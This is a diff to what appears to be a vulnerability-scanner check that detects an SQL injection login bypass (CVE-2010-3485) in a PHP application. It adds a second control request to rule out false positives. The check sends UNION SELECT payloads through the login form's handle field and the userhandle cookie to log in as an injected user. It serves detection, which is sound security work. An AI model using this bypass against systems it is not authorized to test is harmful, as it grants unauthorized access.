@@ -24,9 +24,12 @@
 # compares the submitted password with that injected hash:
 #   - POST <entry>?do=login, handle=<payload with sha1(<pw2>)>, password=<pw> first
 #     (control: hash mismatch, must be refused), then the same with sha1(<pw>)
-#     (must log in: 3xx redirect or "Login Successfull").
+#     (must log in: 3xx redirect or "Login Successfull"), then the control again
+#     (must still be refused: rules out a WAF / rate limiter that starts
+#     redirecting after the first attack).
 #   - GET <entry> with Cookie userhandle=<payload with <tok2>>; userpass=<tok> first
-#     (control, must not redirect), then the same with <tok> in the payload (3xx).
+#     (control, must not redirect), then the same with <tok> in the payload (3xx),
+#     then the control again (must still not redirect).
 # A random user name matches no account, so the only row that can log in is the
 # injected one: the true/false pair proves the input reaches the SQL query (QoD 97).
 # The login opens a PHP session for the injected (non-admin, level 0) user, nothing
@@ -52,7 +55,9 @@ description: |
   UNION SELECT that returns one made-up user row whose password hash is chosen by
   the feed. The first request uses a hash that does not match the submitted
   password and must be refused; the second uses the matching hash and must be
-  logged in (redirect or "Login Successfull"). The login can only succeed if the
+  logged in (redirect or "Login Successfull"); the first request is then sent
+  again and must still be refused, which rules out a filter that starts
+  redirecting after the first attack. The login can only succeed if the
   application read the injected row, which proves the SQL injection. Each input is
   reported as its own finding. The login opens a session for a made-up user
   without administrator rights; nothing is written to the database. When neither
@@ -134,6 +139,16 @@ steps:
   - id: init-pinj
     action: set_var
     var_name: pinj
+    var_value: {status: 0, body: ""}
+
+  - id: init-precheck
+    action: set_var
+    var_name: prck
+    var_value: {status: 0, body: ""}
+
+  - id: init-crecheck
+    action: set_var
+    var_name: crck
     var_value: {status: 0, body: ""}
 
   - id: init-cctl
@@ -222,6 +237,22 @@ steps:
     body: "handle={{rv.post_true}}&password={{rv.pw}}&do=login&aaa=Login"
     store_as: pinj
 
+  # Same control again: a WAF / rate limiter that starts redirecting after the
+  # first attack would redirect this one too, so the pair would prove nothing.
+  - id: post-recheck
+    action: http_request
+    condition: "fp.ok && post_found == \"\" && pctl.status == 200 && pinj.status != 0"
+    method: POST
+    path: "{{dir}}/{{fp.entry}}?do=login"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "handle={{rv.post_false}}&password={{rv.pw}}&do=login&aaa=Login"
+    store_as: prck
+
   # ── userhandle cookie (CVE-2010-3485) — control first: userpass mismatch.
   - id: cookie-control
     action: http_request
@@ -249,6 +280,19 @@ steps:
       Cookie: "userhandle={{rv.cookie_true}}; userpass={{rv.tok}}"
     store_as: cinj
 
+  - id: cookie-recheck
+    action: http_request
+    condition: "fp.ok && cookie_found == \"\" && cctl.status == 200 && cinj.status != 0"
+    method: GET
+    path: "{{dir}}/{{fp.entry}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Cookie: "userhandle={{rv.cookie_false}}; userpass={{rv.tok}}"
+    store_as: crck
+
   # A login is a 3xx reply (header("Location")), or a 200 page that says
   # "Login Successfull" / warns that the Location header could not be sent
   # (display_errors on, output already started).
@@ -262,11 +306,11 @@ steps:
       };
       let post = "";
       let cookie = "";
-      if fp.ok && post_found == "" && pctl.status == 200 && !logged.call(pctl.status, pctl.body) && logged.call(pinj.status, pinj.body) {
-        post = dir + "/" + fp.entry + "?do=login: handle " + rv.u + "\" UNION SELECT <row with sha1 of the submitted password> was logged in (HTTP " + pinj.status + "), the same row with a non-matching hash was refused (HTTP " + pctl.status + ")";
+      if fp.ok && post_found == "" && pctl.status == 200 && !logged.call(pctl.status, pctl.body) && logged.call(pinj.status, pinj.body) && prck.status == 200 && !logged.call(prck.status, prck.body) {
+        post = dir + "/" + fp.entry + "?do=login: handle " + rv.u + "\" UNION SELECT <row with sha1 of the submitted password> was logged in (HTTP " + pinj.status + "), the same row with a non-matching hash was refused before and after (HTTP " + pctl.status + " / " + prck.status + ")";
       }
-      if fp.ok && cookie_found == "" && cctl.status == 200 && !logged.call(cctl.status, cctl.body) && logged.call(cinj.status, cinj.body) {
-        cookie = dir + "/" + fp.entry + ": cookie userhandle=" + rv.u + "\" UNION SELECT <row with password = userpass cookie> was logged in (HTTP " + cinj.status + "), the same row with a non-matching password was not (HTTP " + cctl.status + ")";
+      if fp.ok && cookie_found == "" && cctl.status == 200 && !logged.call(cctl.status, cctl.body) && logged.call(cinj.status, cinj.body) && crck.status == 200 && !logged.call(crck.status, crck.body) {
+        cookie = dir + "/" + fp.entry + ": cookie userhandle=" + rv.u + "\" UNION SELECT <row with password = userpass cookie> was logged in (HTTP " + cinj.status + "), the same row with a non-matching password was not, before and after (HTTP " + cctl.status + " / " + crck.status + ")";
       }
       #{ post: post, cookie: cookie }
 
